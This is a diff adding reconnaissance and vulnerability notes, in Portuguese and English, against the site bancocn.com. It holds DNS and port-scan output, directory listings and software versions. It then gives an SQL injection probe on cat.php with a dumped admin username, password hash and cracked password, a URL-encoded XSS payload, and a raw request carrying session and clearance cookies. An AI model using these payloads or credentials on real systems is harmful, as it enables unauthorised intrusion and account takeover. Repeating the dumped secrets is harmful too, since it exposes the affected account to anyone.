@@ -1,0 +1,74 @@
+Email: contato@bancocn.com
+Email: emprestimos@bancocn.com
+
+Tel: +835 66 7070
+
+Name Server: MEGAN.NS.CLOUDFLARE.COM
+Name Server: NOEL.NS.CLOUDFLARE.COM
+bancocn.com has address 172.67.192.199
+bancocn.com has address 104.21.52.8
+
+ENUMERACAO DE SERVICE
+PORT     STATE SERVICE    VERSION
+80/tcp   open  tcpwrapped
+|_http-title: Site doesn't have a title (text/plain; charset=UTF-8).
+|_http-server-header: cloudflare
+443/tcp  open  tcpwrapped
+|_http-title: 400 The plain HTTP request was sent to HTTPS port
+|_http-server-header: cloudflare
+8080/tcp open  http       Cloudflare http proxy
+|_http-title: Site doesn't have a title (text/plain; charset=UTF-8).
+|_http-server-header: cloudflare
+8443/tcp open  tcpwrapped
+|_http-title: 400 The plain HTTP request was sent to HTTPS port
+|_http-server-header: cloudflare
+
+Directory listing: 
+        http://www.bancocn.com/assets/
+        http://www.bancocn.com/images/
+        http://www.bancocn.com/css/
+        http://www.bancocn.com/classes/
+
+
+informations disclosure
+Apache/2.4.29 (Ubuntu)
+
+
+Programing language
+PHP 5.6.40
+
+database
+MySQL
+
+JavaScripts libraries
+jQuery 1.12.4
+jQuery migrate 1.4.1
+
+
+Vulnerabilidade
+
+SQL Injection
+http://www.bancocn.com/cat.php?id=2'
+        id = 1
+        nameuser = admin
+        password = 7b71be0e85318117d2e514ce2a2e222c
+        password_decripted = senhafoda
+
+
+XSS Cross Site Scripting
+http://www.bancocn.com/cat.php?id=2%27%3Cscript%3Ealert(1)%3C/script%3E
+
+
+=============================================
+
+GET /cat.php?id=2 HTTP/1.1
+Host: www.bancocn.com/
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Cookie: cf_clearance=.h5_6Y.OgLQswtExekwzo7IJzBfzmZS8GR9H5vxA9pE-1770148336-1.2.1.1-LxTegX7rvyrsDn7Pz1F2C3moX9Dy.6U6lzvKzail4.VG7DCWB0Bgnudh3EiuPJj7nOdKBv4wt_kic_517VsHoWsR2FNMd3qpvqwDS6Ifsdxo1acoK03EHf5u2eo.n2X43ZOVk46CD0C1Hog.j02s1XkZIur4cWRZqiDK.CCe2BMM2eNT_ZTkl8jyZ5.g4T9btlVaBTRJ7mst0hCvfAMjUUEJljcAT.D9MR_.vhjj3HA; PHPSESSID=ms1gu96pv7lhjj24lunic1g122
+Upgrade-Insecure-Requests: 1
+Priority: u=0, i
+
